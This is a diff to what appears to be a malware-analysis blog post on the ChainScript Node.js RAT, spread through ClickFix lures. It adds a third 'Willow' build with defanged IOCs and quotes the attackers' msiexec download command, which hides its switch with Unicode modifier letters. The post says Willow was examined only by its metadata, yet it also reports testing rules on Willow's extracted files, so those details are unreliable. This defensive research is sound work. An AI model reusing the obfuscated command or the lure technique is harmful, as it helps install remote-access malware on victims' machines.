@@ -8,7 +8,7 @@ tags: [clickfix, chainscript, nodejs, msi, etherhiding, sigma, yara]
 ## TL;DR
 * A ClickFix chain that starts from a hijacked WordPress site, goes through a TDS and a localised "Checking if you are human" lure, and ends with the victim pasting an `msiexec` command into the Run dialog
 * The command downloads a trojanized MSI (disguised as a Spotify installer) that installs a bundled Node.js runtime and a JavaScript backdoor: a newer build (***Saffron24***, built 25 November 2026) of the ***ChainScript*** RAT
-* A second build with a Microsoft Teams lure (***Lime62***, built 3 December 2026) was served by the same hijacked site just under eight days later, with the same agent features and the same C2: only the names, the token, the lure and the delivery domain changed
+* A second build with a Microsoft Teams lure (***Lime62***, built 3 December 2026) was served by the same hijacked site just under eight days later, with the same agent features and the same C2: only the names, the token, the lure and the delivery domain changed. A third build (***Willow***, Visual C++ Redistributable lure, created 6 December) arrived through the same chain from yet another delivery domain
 * The `msiexec` switch is written with Unicode modifier letters (`-pᵃcᵏagᵉ`), which msiexec still accepts as `/package`, but which defeats detections looking for the literal switch. Lab-tested
 * Compared to the August and October builds, it persists through a Run key only, has contract-based C2 discovery switched off (the C2 is hardcoded in the packed config) and adds a ***form keylogger*** that reads text fields through Windows UI Automation
 * The Polygon resolver contracts behind the family are public, so their current C2 domains can be read straight from the chain. The contract of the August build and this sample's C2 have nothing in common, which fits the operators moving away from on-chain discovery
@@ -28,7 +28,7 @@ crownherliving[.]com (hijacked WordPress site, injected loader)
 ```
 
 ## Prologue
-What started as a simple follow-up on a sample from ***malware-traffic-analysis***, in which a NetSupport RAT was supposed to be dropped using ClickFix, turned interesting when the delivered payload turned out to be a newer build of ***ChainScript***, a Node.js RAT that has been around since at least August 2026. While I was finishing this post, Unit 42 published a December build of the same toolkit, so this analysis covers two builds of my own and compares them with three public ones.
+What started as a simple follow-up on a sample from ***malware-traffic-analysis***, in which a NetSupport RAT was supposed to be dropped using ClickFix, turned interesting when the delivered payload turned out to be a newer build of ***ChainScript***, a Node.js RAT that has been around since at least August 2026. While I was finishing this post, Unit 42 published a December build of the same toolkit, so this analysis covers three builds of my own (the third only by its metadata) and compares them with the public ones.
 
 ## Related research
 This family has already been covered publicly, so credit where it's due:
@@ -729,7 +729,12 @@ While preparing this post, the same hijacked site served a second ChainScript bu
 
 Otherwise, it is a close copy of ***Saffron24***. The names change with every build (folder and task name ***Lime62*** / ***Lime62Core***, entry script ***BeigeUmberFlax.js***, config store ***LimeJadeVector.dat***, launcher ***CrimsonCanyon.vbs***, so its Run key value would be ***Lime62Core*** and not ***Saffron24Cast***), but the features list of ***agent-version.json*** is identical, and the packed config (`buildSeed` ***5c318a11a9***) differs only in the agent token: the same ***ws://fassstcheckd[.]com:3857*** panel, the same timings and no `contractDiscovery` section. So, between the two builds, the operators changed the lure, the build and the delivery domain, but not the C2. The summary information of both MSIs is also identical in the fields that are not the lure text (page count 500, word count 10, "Windows Installer XML Toolset ()" as the creating application).
 
-### A third build, from Unit 42
+### A third build, a few days later
+A third build reached me through the same chain a few days later, from a different delivery URL: ***hxxp://adsvertcheckcl[.]com/tokens*** (note the plural path). The MSI, ***Willow-a151dbcd.msi*** (SHA256 ***b53efe3ef540afcb19138f6230881b326480dc0825a53e712b0ee711ac5fb9b2***), was created on 6 December 2026 and uses a third lure: "Microsoft Visual C++ 2015-2022 Redistributable (x64) setup", author "Microsoft Corporation". Its summary information has the same fields as the other two builds (page count 500, word count 10, "Windows Installer XML Toolset ()" as the creating application).
+
+I did not analyse this one beyond its metadata, so I cannot say anything about its C2 or config. Its `install-meta.json` follows the same format, with new names: folder and task name ***Willow*** / ***WillowCloud***, entry script ***SolarForestSepia.js***, config store ***VermilionGarnetSummit.dat***, launcher ***SalmonMapleOpal.vbs*** and `buildSeed` ***a1a284944b***. If it behaves like the first two, its Run key value would be ***WillowCloud*** [not observed].
+
+### A fourth build, from Unit 42
 After I finished this analysis, Unit 42 published a December build (observed 7 December 2026) with the same delivery trick: `msiexec.exe -Q /pa<modifier letters>Ge "hxxp://fitrecorscs[.]help/ms-calidion"`, launched from the Run dialog. The modifier letters differ from the ones in this sample (U+1D9C and U+1D43 instead of U+1D43, U+1D4F and U+1D49), which is another sign that the operators vary the spelling, and why a rule should look for any non-ASCII character in a switch and not for a fixed string.
 
 What differs from the builds above, according to their report:
@@ -769,6 +774,15 @@ The `wra-` prefix, the `//B` `wscript` launcher, the Run key persistence and the
 | filename         | LimeJadeVector.dat                                                                           | Packed config, second build                                                                                |
 | domain | adscheckvetoke[.]com | MSI delivery, second build (Lime62) |
 | url | hxxp://adscheckvetoke[.]com/token | MSI download, second build (Lime62) |
+| domain | adsvertcheckcl[.]com | MSI delivery, third build (Willow) |
+| url | hxxp://adsvertcheckcl[.]com/tokens | MSI download, third build (Willow) |
+| sha256 | b53efe3ef540afcb19138f6230881b326480dc0825a53e712b0ee711ac5fb9b2 | Willow-a151dbcd.msi, third build (Microsoft Visual C++ Redistributable lure) |
+| filename | Willow-a151dbcd.msi | Trojanized MSI, "Microsoft Visual C++ 2015-2022 Redistributable (x64) setup" by "Microsoft Corporation" |
+| string | a1a284944b | `buildSeed` of the third build (Willow) |
+| filename | SolarForestSepia.js | Agent entry script, third build |
+| filename | SalmonMapleOpal.vbs | Launcher, third build |
+| filename | VermilionGarnetSummit.dat | Packed config, third build |
+| registry | HKCU\Software\Microsoft\Windows\CurrentVersion\Run\WillowCloud | Expected autostart value of the third build (from `taskName`; not observed) |
 | registry         | HKCU\Software\Microsoft\Windows\CurrentVersion\Run\Saffron24Cast                             | `wscript.exe //B "<install dir>\CrimsonPixel.vbs"`                                                         |
 | registry         | HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\StartupApproved\Run\Saffron24Cast    | `020000000000000000000000` (enabled)                                                                       |
 | registry         | HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU                               | Pasted `msiexec` command line (victim artifact)                                                            |
@@ -993,7 +1007,7 @@ rule ChainScript_Launcher
         filesize < 10KB and all of ($a*) and 2 of ($b*)
 }
 ```
-I tested the rules against the files of this sample, against the `install-meta.json` of the second build (***Lime62***, which ChainScript_InstallMeta_JSON also matches) and against two similar-looking benign files, so they have not been run at scale. Expect to tune them if they are used for hunting.
+I tested the rules against the extracted files of this sample, against the `install-meta.json` of the second build (***Lime62***) and against the extracted files of the third one (***Willow***): both rules matched its `install-meta.json`, `launch.js` and its launcher VBS, which has yet another random name. I also checked that they do not match two similar-looking benign files, but they have not been run at scale. Expect to tune them if they are used for hunting.
 
 ## MITRE ATT&CK mapping
 Based on the code and behaviour described above. Capabilities that are in the agent but were not observed running (for example the operator commands) are marked with *code*.
